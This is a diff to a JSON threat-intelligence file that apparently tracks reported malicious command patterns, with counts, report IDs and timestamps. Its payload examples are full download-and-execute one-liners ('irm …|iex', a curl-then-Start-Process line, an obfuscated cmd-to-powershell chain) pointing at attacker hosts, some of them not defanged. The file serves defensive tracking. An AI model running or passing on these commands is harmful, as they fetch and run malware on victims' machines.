@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 223,
-    "ReportCount": 224,
+    "DistinctPayloadCount": 224,
+    "ReportCount": 225,
     "FirstSeen": "2026-12-09T06:04:05.058000+00:00",
-    "LastSeen": "2026-12-10T08:18:22.960000+00:00",
+    "LastSeen": "2026-12-10T13:18:55.812000+00:00",
     "ReportIds": [
       "cmxfq3bxh01fh0omlelt39xzg",
       "cmxfq3w9501hd0oml1vbefpya",
@@ -229,9 +229,11 @@
       "cmxgp8fk609vp0oml60123l90",
       "cmxh63j5t04la0omlbo2pxqn3",
       "cmxh63so004lr0oml1qscrvd6",
-      "cmxhabw2g00q70omlcxobt2qc"
+      "cmxhabw2g00q70omlcxobt2qc",
+      "cmxhl2ebe01hq0omlm4uc4huw"
     ],
     "PayloadExamples": [
+      "irm fastpkg64.cc/59r61y|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=001a|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=002c|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=014b|iex",
@@ -459,10 +461,10 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 25,
-    "ReportCount": 25,
+    "DistinctPayloadCount": 26,
+    "ReportCount": 26,
     "FirstSeen": "2026-12-07T23:05:25.432000+00:00",
-    "LastSeen": "2026-12-10T11:07:37.893000+00:00",
+    "LastSeen": "2026-12-10T13:18:16.547000+00:00",
     "ReportIds": [
       "cmxdvp2sz023i0oml1yuppxyx",
       "cmxdxofmm02oy0oml2q3wlwd4",
@@ -488,7 +490,8 @@
       "cmxggjvgo05er0omleid614le",
       "cmxggp09x05n20oml285l0g8k",
       "cmxgymrn304970oml0v37x6ub",
-      "cmxhgdjo901b80oml9tcgwh64"
+      "cmxhgdjo901b80oml9tcgwh64",
+      "cmxhl1k2x01gq0omlcml28v1f"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -510,6 +513,7 @@
       "irm 'cloflare-codes.beer/66d317bee399dadd'|iex;",
       "irm 'cloflare-codes.beer/703c1d858e4332b1'|iex;",
       "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;",
+      "irm 'cloflare-codes.beer/909a3e5e73ae1be9'|iex;",
       "irm 'cloflare-codes.beer/9f3b2eecd5069013'|iex;",
       "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
       "irm 'cloflare-codes.beer/b9a90f8b04dcafc7'|iex;",
@@ -734,9 +738,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 2,
-    "ReportCount": 30,
+    "ReportCount": 32,
     "FirstSeen": "2026-12-07T15:08:25.151000+00:00",
-    "LastSeen": "2026-12-10T08:12:03.790000+00:00",
+    "LastSeen": "2026-12-10T13:19:54.503000+00:00",
     "ReportIds": [
       "cmxdenn9z000h0omlqqwybw3a",
       "cmxdepkj8003l0omly20noegb",
@@ -767,7 +771,9 @@
       "cmxgym7ja047q0oml1n3pmgml",
       "cmxh88np605020omluyt2v6h2",
       "cmxh9s1mx00110omlmgux0zzc",
-      "cmxha3rj600j30oml3eeq7xo5"
+      "cmxha3rj600j30oml3eeq7xo5",
+      "cmxhl0ty701fg0oml6ixvw98n",
+      "cmxhl3nmi01je0oml4z4a7kji"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/c51-4347-a849-277d05af17c/-/raw/main/42d3-a28c-7c2cd855807e | IEX",
@@ -777,9 +783,9 @@
   {
     "Pattern": "IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
     "DistinctPayloadCount": 1,
-    "ReportCount": 7,
+    "ReportCount": 8,
     "FirstSeen": "2026-12-07T15:30:02.927000+00:00",
-    "LastSeen": "2026-12-09T18:16:43.166000+00:00",
+    "LastSeen": "2026-12-10T13:18:58.873000+00:00",
     "ReportIds": [
       "cmxdffgmq000i0omlp1sv54q7",
       "cmxdfhkjb005c0omlmfua0gf4",
@@ -787,7 +793,8 @@
       "cmxe8l3ae04mo0omlo57ujy5f",
       "cmxen37xz06030omlgy2cl2ck",
       "cmxenk2x0064f0omllbh1s292",
-      "cmxgg9i7604sl0oml1kaqc7jf"
+      "cmxgg9i7604sl0oml1kaqc7jf",
+      "cmxhl2gr201hz0oml3pq4b2wn"
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
@@ -796,16 +803,17 @@
   {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 6,
+    "ReportCount": 7,
     "FirstSeen": "2026-12-03T15:09:17.107000+00:00",
-    "LastSeen": "2026-12-10T09:22:28.114000+00:00",
+    "LastSeen": "2026-12-10T13:19:01.547000+00:00",
     "ReportIds": [
       "cmx7oxco30ejq0omle7mq08wh",
       "cmxderbqu005n0omlg59fptiz",
       "cmxdfuu0300mc0oml3kxet0or",
       "cmxdy3o2w02x90omloz5wh78m",
       "cmxen4fay061s0omlvhtmoqhg",
-      "cmxhcmb0h019x0oml1qy69j3q"
+      "cmxhcmb0h019x0oml1qy69j3q",
+      "cmxhl2ira01ig0oml2ktr52aj"
     ],
     "PayloadExamples": [
       "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
@@ -1109,6 +1117,19 @@
     ],
     "PayloadExamples": [
       "cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m https://hostmail2276[.]net/b/8grZyPNo?d>wlr&f^indstr /c:\"$sm6ehouo=1\" wlr>zuw.ps1&type zuw.ps1|power^shell -"
+    ]
+  },
+  {
+    "Pattern": "cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-10T13:30:09.900000+00:00",
+    "LastSeen": "2026-12-10T13:30:09.900000+00:00",
+    "ReportIds": [
+      "cmxhlgujb01l60oml0ll0defj"
+    ],
+    "PayloadExamples": [
+      "cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m https://hostmail2276[.]net/b/nLujtXAP?d>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -"
     ]
   },
   {
